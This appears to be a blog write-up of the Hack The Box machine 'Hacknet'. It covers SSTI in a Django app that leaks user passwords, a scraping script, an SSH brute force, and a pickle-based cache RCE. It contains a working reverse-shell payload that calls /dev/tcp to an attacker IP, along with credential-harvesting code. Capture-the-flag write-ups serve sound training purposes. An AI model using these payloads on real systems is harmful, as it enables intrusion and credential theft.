@@ -1,0 +1,237 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Hacknet - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Hacknet, a medium Hack The Box machine: XSS and SSTI in a Django social app, a reverse proxy bypass, and pickle-backed cache RCE.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Hacknet</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-01-05">January 5, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Django</span>
+                <span class="writeup-tag">XSS</span>
+                <span class="writeup-tag">SSTI</span>
+                <span class="writeup-tag">Reverse Proxy Bypass</span>
+                <span class="writeup-tag">Pickle Deserialization</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/hacknet/hacknet.png" alt="Hacknet" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-01-05 21:43 EST" width="1143" height="452" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/02.png" alt="http://hacknet.htb 200 OK CountryRESERVEDZZ, HTML5, HTTPServernginx/1.22.1, IP10." width="1910" height="178" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/03.png" alt="There is no right and wrong. There's only fun and boring" width="1424" height="545" loading="lazy" decoding="async"></figure>
+          <p>We create an account.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/04.png" alt="Framework Web Lenguaje de programacion" width="621" height="343" loading="lazy" decoding="async"></figure>
+          <p>It detects Django and Nginx? That definitely suggests a reverse proxy.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/05.png" alt="Contacts" width="979" height="254" loading="lazy" decoding="async"></figure>
+          <p>Our username is reflected, so SSTI or XSS are worth trying.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/06.png" alt="AI Hacker Turns to Meditation, Accidentally Hacks Zen Garden. In a bid for inner peace, ro" width="1884" height="94" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/07.png" alt="Examinal" width="1221" height="488" loading="lazy" decoding="async"></figure>
+          <p>That file upload panel is curious.</p>
+          <p>Not vulnerable to SSTI.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/08.png" alt="‘scrollingtext”New Virus Disguised as Tech Support Actually Fixes Computers. Confused use" width="1622" height="79" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/09.png" alt="You can go to search and find some users" width="435" height="164" loading="lazy" decoding="async"></figure>
+          <p>We can search users.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/10.png" alt="Specializes in creating and exploiting backdoors in systems. Rlways leaves a way back in a" width="1313" height="747" loading="lazy" decoding="async"></figure>
+          <p>OK.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/11.png" alt="An expert in exploit development and vulnerability research. Loves crafting new waus to" width="1439" height="224" loading="lazy" decoding="async"></figure>
+          <p>Since we can message every user and send them a contact request, let's write a Python script to test for XSS: send messages and contact requests and see who responds.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/12.png" alt=" gobuster dir -u http://hacknet.htb/ -w /usr/share/seclists/Discovery/Web-Content/directo" width="1257" height="565" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/13.png" alt="Prefty  Raw  Hex" width="899" height="315" loading="lazy" decoding="async"></figure>
+          <p>That is how the contact request is sent.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/14.png" alt="Specializes in creating and exploiting backdoors in systems. Aluays leaves a way back in" width="1499" height="423" loading="lazy" decoding="async"></figure>
+          <p>Curious.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/15.png" alt="Referer: http://hacknet.htb/profile/7" width="810" height="206" loading="lazy" decoding="async"></figure>
+          <p>The CSRF token doesn't change, so there is no need to extract it. Let's pull every profile name to learn the user ID range.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/16.png" alt=") curl -s http://hacknet.htb/profile/2 -H 'Cookie: &lt;redacted&gt;" width="1854" height="124" loading="lazy" decoding="async"></figure>
+          <p>That leaves just the name.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/17.png" alt="» for 1 in $(seq 0 50); do echo $i &amp; curl -s “http://hacknet.htb/profile/$i -H 'Cookie:" width="1909" height="260" loading="lazy" decoding="async"></figure>
+          <p>There are 25 users.</p>
+          <p>7 of which are private.</p>
+          <p>Let's send the requests.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/18.png" alt="» for i in $(seq 0 25); do curl -s http://hacknet.htb/contacts?action=requestsuserId=$i " width="1908" height="81" loading="lazy" decoding="async"></figure>
+          <p>They are all requested now.</p>
+          <p>Let's see if anyone accepts.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/19.png" alt="O 8 Noseguro http://hacknet.htb/message/63" width="459" height="129" loading="lazy" decoding="async"></figure>
+          <p>63 messages?</p>
+          <p>OK.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/20.png" alt="403 Forbidden" width="1236" height="253" loading="lazy" decoding="async"></figure>
+          <p>So there IS a reverse proxy: the server behind it (Django or whatever) gives a normal 404, but the reverse proxy sends that instead.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/21.png" alt="The requested resource was not found on this server." width="821" height="171" loading="lazy" decoding="async"></figure>
+          <p>And we can bypass the reverse proxy - very interesting.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/22.png" alt="$.get( /likes/ + post_num, function( data ) {" width="404" height="87" loading="lazy" decoding="async"></figure>
+          <p>There is a likes endpoint.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/23.png" alt="$.get( /comments/ + post_num, function( data ) {" width="480" height="92" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/24.png" alt="$.post( /comment”, {article: post_num, text: comment_text.val()}, function( data ) {" width="672" height="45" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/25.png" alt="FORa@rOLen 2880" width="1338" height="667" loading="lazy" decoding="async"></figure>
+          <p>Curious - we did not see this coming.</p>
+          <p>What is happening? We had changed our name to an SSTI payload.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/26.png" alt="{{ users.values }}" width="669" height="229" loading="lazy" decoding="async"></figure>
+          <p>Nothing happened.</p>
+          <p>But when we like a post and click on "likes", the profiles of everyone who liked it appear.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/27.png" alt="¥ sophisticated attacks. Managed" width="449" height="115" loading="lazy" decoding="async"></figure>
+          <p>And hovering over each photo shows the username - and since ours is an SSTI payload, it gets rendered.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/28.png" alt="ical hacking is about mak" width="803" height="805" loading="lazy" decoding="async"></figure>
+          <p>We get passwords and everything.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/29.png" alt="&amp;#X27;pasSWOTAA#X27; ¢ &amp;#x27HIXHUNTITI&amp;#XDT;, &amp;#X27;picturessx27;: &amp;#x27:2.Jpga#x27;, &amp;#x2" width="1599" height="481" loading="lazy" decoding="async"></figure>
+          <p>OK, so we have SSTI - let's try running commands.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/30.png" alt=".22 HackNet - Explore x  Server Error (500)" width="677" height="214" loading="lazy" decoding="async"></figure>
+          <p>It sends that back, so there may be sanitization.</p>
+          <p>OK, if you think about it, we only get</p>
+          <p>OK, so we write a script to grab every user's info, since '{{ users.values }}' only returns the users who liked that specific post - that is what the backend sends.</p>
+          <pre data-language="python"><code>import re  
+import requests  
+import html  
+
+url = "http://hacknet.htb"  
+headers = {  
+    'Cookie': "&lt;redacted&gt;; sessionid=xiziglvn9skpqwd1zranvu0o2cvuv0ye"  
+}  
+
+all_users = set()
+
+for i in range(1, 31):   
+    requests.get(f"{url}/like/{i}", headers=headers)  
+    text = requests.get(f"{url}/likes/{i}", headers=headers).text  
+  
+    img_titles = re.findall(r'&lt;img [^&gt;]*title="([^"]*)"', text)  
+    if not img_titles:  
+        continue  
+    last_title = html.unescape(img_titles[-1])  
+
+    if "&lt;QuerySet" not in last_title:  
+        requests.get(f"{url}/like/{i}", headers=headers)  
+        text = requests.get(f"{url}/likes/{i}", headers=headers).text  
+        img_titles = re.findall(r'&lt;img [^&gt;]*title="([^"]*)"', text)  
+        if img_titles:  
+            last_title = html.unescape(img_titles[-1])  
+
+    emails = re.findall(r"'email': '([^']*)'", last_title)  
+    passwords = re.findall(r"'password': '([^']*)'", last_title)  
+
+    for email, p in zip(emails, passwords):  
+        username = email.split('@')[0]  
+        all_users.add(f"{username}:{p}")  
+
+for item in all_users:  
+    print(item)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/31.png" alt="rootbreaker :&lt;redacted&gt;" width="374" height="737" loading="lazy" decoding="async"></figure>
+          <p>We can try the whole list against SSH.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/32.png" alt="Hydra v9.4 (c) 2022 by van Hauser/THC &amp; David Maciejak - Please do not use in military or " width="1595" height="211" loading="lazy" decoding="async"></figure>
+          <p>We have credentials.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/33.png" alt="mikey@hacknet:~$ 1s -la" width="873" height="479" loading="lazy" decoding="async"></figure>
+          <p>That .gnupg catches my attention.</p>
+          <p>Since this is a Django environment, there is one thing worth trying: the "Pickle-Backed Session Cookie RCE".</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/34.png" alt="enabled (or a custom serializer that deserialises pickle), Django decrypts and unpickles t" width="1045" height="296" loading="lazy" decoding="async"></figure>
+          <p>For that we need the project to use PickleSerializer and to have the SECRET_KEY.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/35.png" alt="mikey@hacknet : /var/www/HackNet/HackNet$ cat settings.py" width="718" height="254" loading="lazy" decoding="async"></figure>
+          <p>We have the SECRET_KEY.</p>
+          <p>And we can pull it off through Django's FileBasedCache abuse.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/36.png" alt="WSGI_APPLICATION = 'HackNet.wsgi.application'" width="879" height="517" loading="lazy" decoding="async"></figure>
+          <p>There is the path where it stores the cache.</p>
+          <p>If we can write files there, we get RCE.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/37.png" alt="mikey@hacknet: /var/www/HackNet/HackNet$ cd /var/tmp/django_cache" width="747" height="148" loading="lazy" decoding="async"></figure>
+          <p>We can.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/38.png" alt="s J Clases J Cursos J Bugbounty J ePTv2 J OSINT J Vulnerabilities  Privilege escal" width="850" height="679" loading="lazy" decoding="async"></figure>
+          <p>There is an exploit, but we can do it ourselves like this.</p>
+          <p>The directory is empty at first; for it to hold cache files we must browse the site and hit an endpoint like /explore.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/39.png" alt="mikey@hacknet:/var/tmp/django_cache$" width="994" height="349" loading="lazy" decoding="async"></figure>
+          <p>It creates those files, so now each of them must hold a pickle object that runs a command when Django deserializes it.</p>
+          <p>This script helps with that.</p>
+          <pre data-language="python"><code>import pickle
+import base64
+
+class Exploit:
+    def __reduce__(self):
+        import os
+        return (os.system, (f'bash -c "bash -i &gt;&amp; /dev/tcp/10.10.14.193/4444 0&gt;&amp;1"',),)
+
+payload = base64.b64encode(pickle.dumps(Exploit()))
+print(payload)</code></pre>
+          <p>It generates the object in base64.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/40.png" alt="b' &lt;redacted&gt; DR &lt;redacted&gt; " width="1281" height="158" loading="lazy" decoding="async"></figure>
+          <p>Now each .cache must contain that.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/41.png" alt="mikey@hacknet : /var/tmp/django_cache$ for i in $(1s); do rm -rf $i; echo 'gASVTWAAAAAAAAC" width="1919" height="423" loading="lazy" decoding="async"></figure>
+          <p>And for it to run, we refresh the page.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/42.png" alt="bash: cannot set terminal process group (36541): Inappropriate ioctl for device" width="981" height="232" loading="lazy" decoding="async"></figure>
+          <p>We escalated to sandy.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/43.png" alt="sandy@hacknet : /var/www/HackNet/backups$ 1s -la" width="790" height="258" loading="lazy" decoding="async"></figure>
+          <p>There are encrypted backups.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/44.png" alt="sandy@hacknet:~/.gnupg$ 1s -la" width="700" height="279" loading="lazy" decoding="async"></figure>
+          <p>Keys?</p>
+          <p>A private-keys-v1 directory is dangerous - let's see what's in it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/45.png" alt="sandy@hacknet:~/.gnupg/private-keys-vi.d$ 1s -la" width="973" height="257" loading="lazy" decoding="async"></figure>
+          <p>So let's grab those keys and see if john can crack them.</p>
+          <p>While at it, we move the backups too.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/46.png" alt="connect to 10.10.14.193 from" width="1077" height="769" loading="lazy" decoding="async"></figure>
+          <p>Remember, what we must crack is the armored key.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/47.png" alt="Sandy : &lt;redacted&gt;" width="1919" height="351" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/48.png" alt="Cost 2 (hash algorithm 1:MD5 2:SHA1 3:RIPEMD160 8:SHA256 9:SHA384 10:SHA512 11:SHA224) i" width="987" height="339" loading="lazy" decoding="async"></figure>
+          <p>Now let's go through each backup.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/49.png" alt=" gpg --import armored key.asc" width="1169" height="188" loading="lazy" decoding="async"></figure>
+          <p>This one asks for the key.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/50.png" alt="gpg: cifrado con clave de 1024 bits RSA, ID FC53AFBOD6355F16, creada el 2024-12-29" width="1153" height="505" loading="lazy" decoding="async"></figure>
+          <p>This one asks too.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/51.png" alt="(50, '2024-12-29 20 30 41.806921', 'Alrlght But be careful, okay? Here's the" width="1586" height="30" loading="lazy" decoding="async"></figure>
+          <p>A password?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/hacknet/52.png" alt="sandy@hacknet:~/.gnupg/private-keys-v1.d$ hdck3rsdre3veRywh3re99C" width="812" height="269" loading="lazy" decoding="async"></figure>
+          <p>Yes - root's.</p>
+        </div>
+  </article>
+</body>
+</html>
